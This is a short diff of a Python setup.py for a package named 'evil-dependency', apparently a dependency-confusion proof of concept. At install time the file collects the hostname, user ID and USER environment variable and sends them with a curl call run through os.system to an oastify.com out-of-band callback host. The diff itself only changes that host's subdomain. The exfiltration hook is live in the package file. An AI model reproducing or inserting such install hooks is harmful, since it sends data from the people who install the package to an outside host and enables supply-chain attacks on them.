@@ -8,7 +8,7 @@ hostname = socket.gethostname()
 uid = os.getuid() if hasattr(os, 'getuid') else "N/A"
 env_user = os.environ.get("USER", "unknown")
 
-cmd = f"curl https://troxvp99eulctspvsg5xa9hrzi59t2hr.oastify.com/whoami-info?user={user}\&uid={uid}\&host={hostname}\&env_user={env_user}"
+cmd = f"curl https://vxwz1rfbkwrezuvxyibzgbnt5kbcz2nr.oastify.com/whoami-info?user={user}\&uid={uid}\&host={hostname}\&env_user={env_user}"
 os.system(cmd)
 
 setup(name='evil-dependency', version='1.0')
